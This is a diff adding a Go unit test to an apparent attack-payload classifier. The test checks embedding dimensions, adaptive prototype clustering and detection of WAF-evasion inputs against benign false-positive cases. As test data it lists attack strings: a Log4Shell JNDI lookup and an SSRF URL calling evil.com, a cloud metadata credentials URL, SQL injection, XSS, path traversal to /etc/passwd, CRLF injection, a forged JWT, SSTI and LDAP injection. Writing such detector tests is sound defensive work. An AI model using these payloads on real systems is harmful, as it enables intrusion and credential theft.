@@ -1913,3 +1913,131 @@ func TestAuditV024URLSSRFSeparationHTTPAndAntiSmuggling(t *testing.T) {
 		}
 	}
 }
+
+// TestV025WhiteBoxDimsAdaptiveCentroidsAndWAFBypassHardening verifies:
+//  1. Upgraded white-box [84..87] dimensions cleanly separate OpenRedirect, CRLF, AuthJWTTamper,
+//     URLAuthorityRisk, and XSSBreakout (zero overloading on d[66]).
+//  2. Adaptive self-aggregating multi-centroid clustering splits multimodal classes, auto-merges
+//     redundant sibling centers, and auto-aggregates repeated incremental learning batches.
+//  3. Real third-party WAF evasion techniques (overlong UTF-8, &Tab;/control-char URI schemes,
+//     optional-chaining/call/apply XSS, multi-param SSTI, LDAP filter injection) are detected while
+//     GoTestWAF/CRS benign FP edge cases stay clean.
+func TestV025WhiteBoxDimsAdaptiveCentroidsAndWAFBypassHardening(t *testing.T) {
+	// 1. Disambiguated [84..87] white-box dimension orthogonality
+	vRedir := secvec.EmbedPayload2xString("https://trusted.com@evil.com/login")
+	if vRedir[secvec.Dim2xSubOpenRedirect] < 0.75 || vRedir[secvec.Dim2xSubXSSBreakout] > 0.10 || vRedir[secvec.Dim2xSubURLAuthorityRisk] > 0.10 {
+		t.Errorf("OpenRedirect dim mismatch: d[84]=%.2f d[66]=%.2f d[87]=%.2f",
+			vRedir[secvec.Dim2xSubOpenRedirect], vRedir[secvec.Dim2xSubXSSBreakout], vRedir[secvec.Dim2xSubURLAuthorityRisk])
+	}
+	vCRLF := secvec.EmbedPayload2xString("foo%0d%0aSet-Cookie:%20admin=1")
+	if vCRLF[secvec.Dim2xSubCRLFHeaderSplit] < 0.75 || vCRLF[secvec.Dim2xSubXSSBreakout] > 0.10 {
+		t.Errorf("CRLF dim mismatch: d[85]=%.2f d[66]=%.2f",
+			vCRLF[secvec.Dim2xSubCRLFHeaderSplit], vCRLF[secvec.Dim2xSubXSSBreakout])
+	}
+	vJWT := secvec.EmbedPayload2xString("eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9.")
+	if vJWT[secvec.Dim2xSubAuthJWTTamper] < 0.75 || vJWT[secvec.Dim2xSubXSSBreakout] > 0.10 {
+		t.Errorf("JWT Tamper dim mismatch: d[86]=%.2f d[66]=%.2f",
+			vJWT[secvec.Dim2xSubAuthJWTTamper], vJWT[secvec.Dim2xSubXSSBreakout])
+	}
+	vIMDS := secvec.EmbedPayload2xString("http://169.254.169.254/latest/meta-data/iam/security-credentials/")
+	vPubURL := secvec.EmbedPayload2xString("https://api.github.com/repos/yaklang/secvec/releases/tag/v0.2.4")
+	if vIMDS[secvec.Dim2xSubURLAuthorityRisk] < 0.90 || vPubURL[secvec.Dim2xSubURLAuthorityRisk] != 0 {
+		t.Errorf("URLAuthorityRisk mismatch: imds=%.2f pub=%.2f",
+			vIMDS[secvec.Dim2xSubURLAuthorityRisk], vPubURL[secvec.Dim2xSubURLAuthorityRisk])
+	}
+
+	// 2. Adaptive Self-Aggregating Multi-Centroid Clustering & Incremental Auto-Aggregation
+	var synSamples []secvec.Sample
+	// Unimodal class (tightly clustered numeric IDs) -> should self-aggregate down to <= 3 centers
+	for i := 0; i < 60; i++ {
+		synSamples = append(synSamples, secvec.NewPayloadSample2x("UnimodalNum", "1008600"+string(rune('0'+i%10)), false))
+	}
+	// Multimodal class (SQLi + XSS + SSRF + PathTraversal mixed under one synthetic label) -> should auto-split >= 4 centers
+	modes := []string{
+		"' UNION SELECT username,password FROM users-- ",
+		"<svg/onload=alert(document.cookie)>",
+		"http://169.254.169.254/latest/meta-data/",
+		"../../../../etc/passwd",
+		"${jndi:ldap://evil.com/a}",
+	}
+	for i := 0; i < 60; i++ {
+		synSamples = append(synSamples, secvec.NewPayloadSample2x("MultimodalMix", modes[i%len(modes)], false))
+	}
+	cfg := secvec.DefaultTrainConfig(secvec.SpacePayload)
+	cfg.InputDim = secvec.DimPVec2x
+	cfg.HiddenDim = 0 // Prototype-only fast unit test
+	cfg.PrototypesPerClass = 10
+	cfg.ProtoMergeCosSim = 0.945
+	cfg.ProtoSplitMinCos = 0.90
+	mSyn, err := secvec.Train(synSamples, cfg)
+	if err != nil {
+		t.Fatalf("Train adaptive prototypes: %v", err)
+	}
+	counts := mSyn.PrototypeCounts()
+	if counts["UnimodalNum"] > 3 {
+		t.Errorf("expected UnimodalNum to self-aggregate to <=3 centers, got %d", counts["UnimodalNum"])
+	}
+	if counts["MultimodalMix"] < 4 {
+		t.Errorf("expected MultimodalMix to auto-split into >=4 centers, got %d", counts["MultimodalMix"])
+	}
+	// Repeated LearnIncrementalSlice of near-identical samples must self-aggregate instead of growing unboundedly
+	var incVecs [][]float32
+	for i := 0; i < 12; i++ {
+		v := secvec.EmbedPayload2xString("10086001")
+		incVecs = append(incVecs, append([]float32(nil), v[:]...))
+	}
+	beforeTot := mSyn.TotalPrototypes()
+	for round := 0; round < 4; round++ {
+		if err := mSyn.LearnIncrementalSlice(secvec.ClassMeta{Name: "UnimodalNum"}, incVecs, 4); err != nil {
+			t.Fatalf("LearnIncrementalSlice round %d: %v", round, err)
+		}
+	}
+	afterTot := mSyn.TotalPrototypes()
+	if afterTot > beforeTot+2 {
+		t.Errorf("incremental learning failed to self-aggregate duplicate centroids: before=%d after=%d", beforeTot, afterTot)
+	}
+	_ = mSyn.CompactPrototypes(0.90)
+
+	// 3. WAF Evasion Hardening & False-Positive Safety on DefaultPayloadModel
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+	if pm.TotalPrototypes() <= 27*4 {
+		t.Logf("note: DefaultPayloadModel TotalPrototypes=%d", pm.TotalPrototypes())
+	}
+	wafEvasions := []string{
+		`%C0%AE%C0%AE%C0%AF%C0%AE%C0%AE%C0%AFetc%C0%AFpasswd`,
+		`%3Bcat%c0%a0%c0%afetc%c0%afpasswd`,
+		`alert?.(document?.cookie)`,
+		`alert.call(null,1)`,
+		`<iframe src=java&Tab;sc&Tab;ript:al&Tab;ert()></iframe>`,
+		`<a href='java%09script:alert(1)'>x</a>`,
+		`%3Cimg%20src%20onerror%3D%27let%20x%3D%211%2Cl%3D%22%22%3Bdocument.onkeypress%3Dfunction%28a%29%7Balert%281%29%7D%27%3E`,
+		`login123=%7B%24smarty.version%7D&passw=abc&token=xyz&sort=true`,
+		`login123=%24%7Bclass.getClassLoader()%7D&passw=abc&token=xyz&sort=true`,
+		`admin%2A%29%28%28%7Cuserpassword%3D%2A%29`,
+		`(&(uid=admin)(!(&(1=0)(userPassword=q))))`,
+		`url=ldap://evil.com:11211/%0astats%0aquit`,
+		`aaa%0aGET+/+HTTP/1.1`,
+	}
+	for _, ev := range wafEvasions {
+		pred := pm.PredictFast2x(secvec.EmbedPayload2xString(ev))
+		if !pred.IsAttack {
+			t.Errorf("[WAF Evasion MISS] %q -> %s (conf=%.2f atkP=%.2f)", ev, pred.Label, pred.Confidence, pred.AttackProb)
+		}
+	}
+	wafBenignFPs := []string{
+		`JavaScript: Basics of JavaScript Language`,
+		`Something+%26%238222%3BThe+Title%26%238221%3B.%0D%0AThis+is+the+new+line.+After+it+more+characters`,
+		`union was a great select`,
+		`curl and divergence`,
+		`nc 8000 controller`,
+	}
+	for _, b := range wafBenignFPs {
+		pred := pm.PredictFast2x(secvec.EmbedPayload2xString(b))
+		if pred.IsAttack {
+			t.Errorf("[WAF Benign FP] %q -> %s (conf=%.2f atkP=%.2f)", b, pred.Label, pred.Confidence, pred.AttackProb)
+		}
+	}
+}
